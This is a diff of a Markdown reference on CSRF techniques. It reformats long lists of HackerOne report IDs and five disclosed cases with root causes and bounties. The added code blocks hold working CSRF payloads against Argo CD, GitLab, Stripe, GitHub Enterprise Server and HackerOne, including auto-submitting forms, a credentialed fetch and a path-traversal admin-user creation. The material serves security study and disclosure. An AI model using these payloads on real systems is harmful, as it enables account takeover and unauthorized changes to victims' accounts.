@@ -806,9 +806,51 @@ A POST endpoint accepting `application/json` was assumed CSRF-safe by developers
 
 ## Coverage — additional corpus reports (technique already distilled above; cited for completeness, H1 #ID only)
 
-*Basic login/form CSRF (token omission, static token, form POST)* — #100820, #1003468, #1018270, #101909, #102376, #103787, #1046630, #104931, #1049360, #10563, #1066083, #1086752, #1090838, #1090982, #1091209, #1092678, #109810, #1102018, #110801, #1109544, #111216, #1118501, #1118521, #1121990, #1124540, #1131473, #113857, #113865, #114127, #114430, #1147949, #115158, #115323, #117195, #1183241, #118737, #1208453, #1237321, #125594, #1271944, #127703, #1309435, #131108, #13555, #13583, #136481, #136582, #13705, #140377, #1408745, #141065, #141344, #143321, #144147, #14494, #145583, #1477050, #148517, #14883, #148890, #150018, #151827, #152013, #152052, #153093, #153580, #15412, #155726, #155774, #157956, #157993, #1624421, #1626356, #1629828, #1637761, #1668489, #169699, #170552, #1707680, #171398, #17312, #1741430, #174228, #174328, #174470, #177472, #177508, #177635, #177639, #178831, #182487, #18698, #187520, #1878381, #192131, #195156, #196458, #1971589, #198470, #2029753, #2041007, #205953, #206319, #208734, #2106662, #21069, #215381, #221043, #221432, #2228, #223329, #223333, #223345, #223367, #225100, #225653, #226418, #227725, #227726, #229405, #2294709, #229528, #230428, #230837, #230863, #2326194, #233099, #236349, #239170, #2421, #243094, #249234, #250386, #251918, #260697, #2628, #263498, #2635, #263512, #2638, #2652190, #2652603, #26647, #267865, #267867, #2697588, #2699029, #2712857, #272588, #2736979, #273998, #282490, #283482, #2857, #293016, #2999394, #301862, #301919, #308394, #323005, #3230359, #334139, #334253, #3367292, #339352, #348168, #360834, #361130, #361131, #361184, #361414, #36980, #381237, #386334, #401483, #410099, #415238, #415350, #416682, #416978, #419891, #423022, #45050, #45428, #46736, #47357, #473798, #485684, #49935, #49974, #504514, #505595, #513134, #513137, #534908, #547, #55911, #577920, #583987, #5946, #59660, #629892, #630146, #632017, #6378, #65808, #670924, #6871, #6872, #6888, #6910, #7051, #709537, #7116, #7436, #74595, #7531, #753386, #766205, #766533, #76733, #7849, #7863, #7865, #7870, #7916, #7936, #7962, #799855, #799895, #800356, #805073, #807924, #8216, #8218, #8224, #8226, #8273, #834366, #836187, #840285, #84395, #850022, #856518, #856981, #858255, #866844, #867473, #868561, #868572, #868583, #881855, #8843, #905831, #914232, #919112, #927413, #951292, #95555, #961787, #96470, #975983, #987751, #99647, #99708
+*Basic login/form CSRF (token omission, static token, form POST)* — #100820, #1003468, #1018270
+  #101909, #102376, #103787, #1046630, #104931, #1049360, #10563, #1066083, #1086752, #1090838
+  #1090982, #1091209, #1092678, #109810, #1102018, #110801, #1109544, #111216, #1118501, #1118521
+  #1121990, #1124540, #1131473, #113857, #113865, #114127, #114430, #1147949, #115158, #115323
+  #117195, #1183241, #118737, #1208453, #1237321, #125594, #1271944, #127703, #1309435, #131108
+  #13555, #13583, #136481, #136582, #13705, #140377, #1408745, #141065, #141344, #143321, #144147
+  #14494, #145583, #1477050, #148517, #14883, #148890, #150018, #151827, #152013, #152052, #153093
+  #153580, #15412, #155726, #155774, #157956, #157993, #1624421, #1626356, #1629828, #1637761
+  #1668489, #169699, #170552, #1707680, #171398, #17312, #1741430, #174228, #174328, #174470
+  #177472, #177508, #177635, #177639, #178831, #182487, #18698, #187520, #1878381, #192131
+  #195156, #196458, #1971589, #198470, #2029753, #2041007, #205953, #206319, #208734, #2106662
+  #21069, #215381, #221043, #221432, #2228, #223329, #223333, #223345, #223367, #225100, #225653
+  #226418, #227725, #227726, #229405, #2294709, #229528, #230428, #230837, #230863, #2326194
+  #233099, #236349, #239170, #2421, #243094, #249234, #250386, #251918, #260697, #2628, #263498
+  #2635, #263512, #2638, #2652190, #2652603, #26647, #267865, #267867, #2697588, #2699029
+  #2712857, #272588, #2736979, #273998, #282490, #283482, #2857, #293016, #2999394, #301862
+  #301919, #308394, #323005, #3230359, #334139, #334253, #3367292, #339352, #348168, #360834
+  #361130, #361131, #361184, #361414, #36980, #381237, #386334, #401483, #410099, #415238, #415350
+  #416682, #416978, #419891, #423022, #45050, #45428, #46736, #47357, #473798, #485684, #49935
+  #49974, #504514, #505595, #513134, #513137, #534908, #547, #55911, #577920, #583987, #5946
+  #59660, #629892, #630146, #632017, #6378, #65808, #670924, #6871, #6872, #6888, #6910, #7051
+  #709537, #7116, #7436, #74595, #7531, #753386, #766205, #766533, #76733, #7849, #7863, #7865
+  #7870, #7916, #7936, #7962, #799855, #799895, #800356, #805073, #807924, #8216, #8218, #8224
+  #8226, #8273, #834366, #836187, #840285, #84395, #850022, #856518, #856981, #858255, #866844
+  #867473, #868561, #868572, #868583, #881855, #8843, #905831, #914232, #919112, #927413, #951292
+  #95555, #961787, #96470, #975983, #987751, #99647, #99708
 
-*history.pushState Referer manipulation + custom header bypass* — #1003468, #1010806, #1014593, #102376, #1085336, #1090838, #1090982, #1092678, #109810, #1102018, #1109544, #1147949, #1183241, #118737, #1208453, #141344, #1707680, #1741430, #187520, #1878381, #192131, #195156, #196458, #1971589, #198470, #2029753, #2041007, #205953, #206319, #208734, #2106662, #2228, #223329, #223333, #223345, #223367, #225100, #225653, #226418, #227725, #227726, #229405, #2294709, #229528, #230428, #230837, #230863, #2326194, #233099, #236349, #239170, #2421, #243094, #249234, #250386, #251918, #260697, #2628, #263498, #2635, #263512, #2638, #2652190, #2652603, #26647, #267865, #267867, #2697588, #2699029, #2712857, #272588, #2736979, #273998, #282490, #283482, #2857, #293016, #2999394, #301862, #301919, #308394, #323005, #3230359, #334139, #334253, #3367292, #339352, #348168, #360834, #361130, #361131, #361184, #361414, #36980, #381237, #386334, #401483, #410099, #415238, #415350, #416682, #416978, #419891, #423022, #45050, #45428, #46736, #47357, #473798, #485684, #49935, #49974, #504514, #505595, #513134, #513137, #534908, #547, #55911, #577920, #583987, #5946, #59660, #629892, #630146, #632017, #6378, #65808, #670924, #6871, #6872, #6888, #6910, #7051, #709537, #7116, #7436, #74595, #7531, #753386, #766205, #766533, #76733, #7849, #7863, #7865, #7870, #7916, #7936, #7962, #799855, #799895, #800356, #805073, #807924, #8216, #8218, #8224, #8226, #8273, #834366, #836187, #840285, #84395, #850022, #856518, #856981, #858255, #866844, #867473, #868561, #868572, #868583, #881855, #8843, #905831, #914232, #919112, #927413, #951292, #95555, #961787, #96470, #975983, #987751, #99647, #99708
+*history.pushState Referer manipulation + custom header bypass* — #1003468, #1010806, #1014593
+  #102376, #1085336, #1090838, #1090982, #1092678, #109810, #1102018, #1109544, #1147949, #1183241
+  #118737, #1208453, #141344, #1707680, #1741430, #187520, #1878381, #192131, #195156, #196458
+  #1971589, #198470, #2029753, #2041007, #205953, #206319, #208734, #2106662, #2228, #223329
+  #223333, #223345, #223367, #225100, #225653, #226418, #227725, #227726, #229405, #2294709
+  #229528, #230428, #230837, #230863, #2326194, #233099, #236349, #239170, #2421, #243094, #249234
+  #250386, #251918, #260697, #2628, #263498, #2635, #263512, #2638, #2652190, #2652603, #26647
+  #267865, #267867, #2697588, #2699029, #2712857, #272588, #2736979, #273998, #282490, #283482
+  #2857, #293016, #2999394, #301862, #301919, #308394, #323005, #3230359, #334139, #334253
+  #3367292, #339352, #348168, #360834, #361130, #361131, #361184, #361414, #36980, #381237
+  #386334, #401483, #410099, #415238, #415350, #416682, #416978, #419891, #423022, #45050, #45428
+  #46736, #47357, #473798, #485684, #49935, #49974, #504514, #505595, #513134, #513137, #534908
+  #547, #55911, #577920, #583987, #5946, #59660, #629892, #630146, #632017, #6378, #65808, #670924
+  #6871, #6872, #6888, #6910, #7051, #709537, #7116, #7436, #74595, #7531, #753386, #766205
+  #766533, #76733, #7849, #7863, #7865, #7870, #7916, #7936, #7962, #799855, #799895, #800356
+  #805073, #807924, #8216, #8218, #8224, #8226, #8273, #834366, #836187, #840285, #84395, #850022
+  #856518, #856981, #858255, #866844, #867473, #868561, #868572, #868583, #881855, #8843, #905831
+  #914232, #919112, #927413, #951292, #95555, #961787, #96470, #975983, #987751, #99647, #99708
 
 *Desktop client URI scheme handler CSRF* — #1085336, #1741430, #174228, #174328, #174470
 
@@ -850,35 +892,62 @@ A POST endpoint accepting `application/json` was assumed CSRF-safe by developers
 
 *Interpreters by design / non-findings (excluded)* — #218342, #2905013
 
+## Disclosed Report Citations
+
 The following real, verified bug-bounty / coordinated-disclosure cases extend this skill. Four cases chain CSRF to full ATO; all five are modern (SameSite-era).
 
-11. **Argo CD — SameSite=Lax bypass via sibling subdomain + Content-Type abuse (CVE-2024-22424)** ([GHSA-92mw-q256-5vwg](https://github.com/argoproj/argo-cd/security/advisories/GHSA-92mw-q256-5vwg) · [Writeup](https://blog.calif.io/p/argo-cd-csrf))
+1. **Argo CD — SameSite=Lax bypass via sibling subdomain + Content-Type abuse (CVE-2024-22424)** ([GHSA-92mw-q256-5vwg](https://github.com/argoproj/argo-cd/security/advisories/GHSA-92mw-q256-5vwg), [Writeup](https://blog.calif.io/p/argo-cd-csrf))
     - Subclass: SameSite=None/Lax misconfig chain — same parent-domain bypass + JSON CSRF via missing Content-Type enforcement
-    - Payload: hosted on `marketing.victim.com`, target `argocd.internal.victim.com` → `fetch('https://argocd.internal.victim.com/api/v1/applications', {method:'POST', credentials:'include', body:'{"metadata":{"name":"pwn"},"spec":{"source":{"repoURL":"https://attacker/manifest.git"}}}'})`
+    - Payload:
+      ```javascript
+      fetch('https://argocd.internal.victim.com/api/v1/applications', {
+        method: 'POST',
+        credentials: 'include',
+        body: '{"metadata":{"name":"pwn"},"spec":{"source":{"repoURL":"https://attacker/manifest.git"}}}'
+      });
+      ```
     - Root cause: Argo CD did not enforce `Content-Type: application/json`, and SameSite=Lax is moot when the attacker controls any sibling subdomain of the shared parent
     - Year: 2023 reported, fixed Jan 2024 in 2.7.16/2.8.8/2.9.4
 
-12. **GitLab — CSRF on `/api/graphql` via GET-converted mutations** ([H1 #1122408](https://hackerone.com/reports/1122408))
+2. **GitLab — CSRF on `/api/graphql` via GET-converted mutations** ([H1 #1122408](https://hackerone.com/reports/1122408))
     - Subclass: GET-state-changing endpoint (GraphQL mutations through GET requests)
-    - Payload: `<img src="https://gitlab.com/api/graphql?query=mutation{createSnippet(input:{title:%22x%22,visibilityLevel:public,content:%22pwn%22}){snippet{id}}}">`
+    - Payload:
+      ```html
+      <form action="https://gitlab.com/api/graphql/" id="csrf-form" method="GET">
+        <input name="query" value="mutation CreateSnippet($input: CreateSnippetInput!) {  createSnippet(input: $input) {    errors    snippet {      webUrl      __typename    }    needsCaptchaResponse    captchaSiteKey    __typename  }}">
+        <input name="variables" value='{"input":{"title":"Tesssst Snippet","description":"Hello World","visibilityLevel":"public","blobActions":[{"action":"create","previousPath":"readme.md","content":"reading this.md","filePath":"readme.md"}],"uploadedFiles":[],"projectPath":""}}'>
+      </form>
+      <script>document.getElementById("csrf-form").submit()</script>
+      ```
     - Root cause: backend skipped `X-CSRF-Token` validation when the HTTP method was GET; GraphQL accepted mutations via `?query=mutation{...}` query string
     - Year: 2021 — **$3,370**
 
-13. **Stripe Dashboard — CSRF middleware disabled by code change** ([H1 #1483327](https://hackerone.com/reports/1483327))
+3. **Stripe Dashboard — CSRF middleware disabled by code change** ([H1 #1483327](https://hackerone.com/reports/1483327))
     - Subclass: framework misconfiguration — middleware globally disabled
-    - Payload: `<form method="POST" action="https://dashboard.stripe.com/account/settings" enctype="text/plain"><input name='{"business_name":"pwned","x":"' value='"}'></form>` + auto-submit script
+    - Payload:
+      ```html
+      <form method="POST" action="https://dashboard.stripe.com/account/settings" enctype="text/plain">
+        <input name='{"business_name":"pwned","x":"' value='"}'></form>
+      <script>document.forms[0].submit()</script>
+      ```
     - Root cause: 2022-02-14 deploy inadvertently turned off CSRF middleware across all Stripe Dashboard endpoints
     - Year: 2022 — **$5,000** ($2,500 × 2 researchers)
 
-14. **GitHub Enterprise Server — CSRF bypass via path traversal (CVE-2022-23732)** ([H1 #1497169](https://hackerone.com/reports/1497169))
+4. **GitHub Enterprise Server — CSRF bypass via path traversal (CVE-2022-23732)** ([H1 #1497169](https://hackerone.com/reports/1497169))
     - Subclass: CSRF token validation bypass (path traversal smuggles request past token check)
-    - Payload: `<form method=POST action="https://ghes.victim.com/setup/api/start/..%2f..%2fadmin%2fusers"><input name=login value=attacker></form>`
+    - Payload:
+      ```html
+      <form method=POST action="https://ghes.victim.com/setup/api/start/..%2f..%2fadmin%2fusers"><input name=login value=attacker></form>
+      ```
     - Root cause: router matched the post-traversal path for execution but pre-traversal path for CSRF-protection scope, so the protected endpoint was reached without a valid token
     - Year: 2022 — **$10,000**
 
-15. **HackerOne self — CSRF on social account linking → ATO** ([H1 #1727221](https://hackerone.com/reports/1727221))
+5. **HackerOne self — CSRF on social account linking → ATO** ([H1 #1727221](https://hackerone.com/reports/1727221))
     - Subclass: account-link CSRF (social provider attach without state binding)
-    - Payload: `<img src="https://hackerone.com/users/social_accounts/google?code=ATTACKER_CODE&state=PREDICTABLE">` — victim's browser completes attacker-initiated link flow
+    - Payload:
+      ```html
+      <img src="https://hackerone.com/users/social_accounts/google?code=ATTACKER_CODE&state=PREDICTABLE">
+      ```
     - Root cause: token bound to OAuth-link callback was either reused across attempts or not user-bound, so attacker-issued link callbacks were accepted on the victim's session — attacker's Google account becomes a valid login path = ATO
     - Year: 2022 — informational scope on H1 self-program, but public PoC
 
